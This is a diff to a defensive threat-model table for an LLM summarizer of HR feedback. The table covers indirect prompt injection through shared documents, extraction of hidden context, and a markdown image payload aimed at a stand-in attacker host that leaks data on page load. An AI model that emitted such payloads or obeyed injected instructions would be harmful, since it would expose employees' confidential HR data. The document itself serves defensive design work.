@@ -212,7 +212,7 @@ Mapped to the [OWASP Top 10 for LLM Applications 2026](https://genai.owasp.org/t
 | Indirect prompt injection | LLM01 Prompt Injection | A colleague writes a payload into a `peer_shared` document; it reaches everyone who can read it: subject, chain, HR partner, peers | Summarize each document in its own call (map-reduce), so one payload cannot steer another document's summary; no tools in the summarizer; plain-text output | Week 4 (summarizer), Phase 5 red-team eval |
 | Injection exfiltrates the victim's data | LLM10 Improper Output Handling, LLM02 | `![](https://attacker/?d=...)` rendered by the page leaks data on load | Plain-text rendering, links built in code, CSP `img-src 'self'; connect-src 'self'` | Week 4 |
 | Blast radius of a successful injection | LLM02 Sensitive Information Disclosure | The injection runs with the victim's authority: 12 to 17 documents for an IC, 148 for an HR partner | Retrieval is scoped to the caller, so impact is bounded by their access; HR partners and directors are the high-value targets | Built (scoping); noted for monitoring |
-| HR text in logs and traces | LLM02 | Prompts and retrieved chunks in Bedrock invocation logs, CloudWatch, Langfuse: a second copy of the corpus with a weaker ACL | Invocation logging off, or routed to CloudWatch with a data-protection policy; log ids and counts, not text | Week 4, Phase 5 |
+| HR text in logs and traces | LLM02 | Prompts and retrieved chunks in Bedrock invocation logs, CloudWatch, Langfuse: a second copy of the corpus with a weaker ACL | Invocation logging off, or routed to CloudWatch with a data-protection policy. The app log holds ids and counts: never prompts, completions or document text, and the user's question only as a length and hash. The raw question goes to the trace store, with access control and short retention | Week 4, Phase 5 |
 | Extracting hidden context | LLM08 Hidden Context Exposure | Asking the model to repeat its instructions or the retrieved context | No secrets in the system prompt; the context holds only what the caller may already read | By construction |
 | Over-reaching agent tools | LLM03 Excessive Agency | An agent tool fetches feedback for an employee the model names | Each tool checks OpenFGA with the verified caller; read-only tools | Week 6 |
 | Fabricated or unsupported claims | LLM07 Misinformation | The summary asserts something no document says | Structured `{claim, doc_ids}` output, citation check, unsupported-claim rate in evals | Week 4, Phase 5 |
@@ -221,6 +221,9 @@ Mapped to the [OWASP Top 10 for LLM Applications 2026](https://genai.owasp.org/t
 Not covered by this design: poisoning a document's *content* to bias summaries (LLM05). Any
 employee can write feedback, so in this system it shows up as injection or misinformation and is
 handled there.
+
+Any denial in the after-check is alerted on. With a working pre-filter it should be zero, so a
+nonzero count means the KB misapplied a filter or access changed mid-request.
 
 ## Bedrock Guardrails blind spots
 
